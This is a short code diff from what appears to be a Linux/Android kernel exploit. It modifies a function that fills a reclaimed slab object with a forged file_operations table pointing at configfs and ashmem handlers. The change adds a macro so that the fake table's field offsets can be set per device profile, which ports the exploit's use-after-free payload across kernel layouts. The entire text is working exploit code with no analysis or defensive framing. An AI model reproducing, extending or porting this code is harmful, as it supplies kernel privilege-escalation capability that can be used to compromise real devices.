@@ -14,6 +14,7 @@
 #define RECLAIM_WAITER_OFF 0x140u
 #define RECLAIM_FOPS_OFF 0x200u
 #define RECLAIM_TASK_OFF 0x400u
+#define FOPS_SLOT(field, fallback) (g_profile.layout.field ? g_profile.layout.field : (fallback))
 #define MM_PARTIALS 8u
 #define RECLAIM_PAGES 1024u
 #define KS_HITS 16u
@@ -596,16 +597,17 @@ static void fill_reclaim_payload(uint8_t *p, gl_word page_base) {
     if (TSK_PI_ANCHOR && !g_leak_mode)
         slab_word(p, RECLAIM_TASK_OFF + TSK_PI_ANCHOR, PI_TASK);
 
-    slab_word(p, RECLAIM_FOPS_OFF + FOPS_LLSEEK, 0);
-    slab_word(p, RECLAIM_FOPS_OFF + FOPS_READ, fops_fn(CONFIGFS_READ_FILE));
-    slab_word(p, RECLAIM_FOPS_OFF + FOPS_WRITE, fops_fn(CONFIGFS_WRITE_FILE));
-    slab_word(p, RECLAIM_FOPS_OFF + FOPS_IOCTL, fops_fn(ASHMEM_IOCTL));
+    slab_word(p, RECLAIM_FOPS_OFF + FOPS_SLOT(fops_llseek_off, FOPS_LLSEEK), 0);
+    slab_word(p, RECLAIM_FOPS_OFF + FOPS_SLOT(fops_read_off, FOPS_READ), fops_fn(CONFIGFS_READ_FILE));
+    slab_word(p, RECLAIM_FOPS_OFF + FOPS_SLOT(fops_write_off, FOPS_WRITE), fops_fn(CONFIGFS_WRITE_FILE));
+    slab_word(p, RECLAIM_FOPS_OFF + FOPS_SLOT(fops_ioctl_off, FOPS_IOCTL), fops_fn(ASHMEM_IOCTL));
 #if GL_KERNEL64
-    slab_word(p, RECLAIM_FOPS_OFF + FOPS_COMPAT_IOCTL, fops_fn(ASHMEM_IOCTL));
+    slab_word(p, RECLAIM_FOPS_OFF + FOPS_SLOT(fops_compat_ioctl_off, FOPS_COMPAT_IOCTL),
+              fops_fn(ASHMEM_IOCTL));
 #endif
-    slab_word(p, RECLAIM_FOPS_OFF + FOPS_MMAP, fops_fn(ASHMEM_MMAP));
-    slab_word(p, RECLAIM_FOPS_OFF + FOPS_OPEN, fops_fn(ASHMEM_OPEN));
-    slab_word(p, RECLAIM_FOPS_OFF + FOPS_RELEASE, fops_fn(ASHMEM_RELEASE));
+    slab_word(p, RECLAIM_FOPS_OFF + FOPS_SLOT(fops_mmap_off, FOPS_MMAP), fops_fn(ASHMEM_MMAP));
+    slab_word(p, RECLAIM_FOPS_OFF + FOPS_SLOT(fops_open_off, FOPS_OPEN), fops_fn(ASHMEM_OPEN));
+    slab_word(p, RECLAIM_FOPS_OFF + FOPS_SLOT(fops_release_off, FOPS_RELEASE), fops_fn(ASHMEM_RELEASE));
 }
 
 static int setup_socket_reclaim(gl_word page_base) {
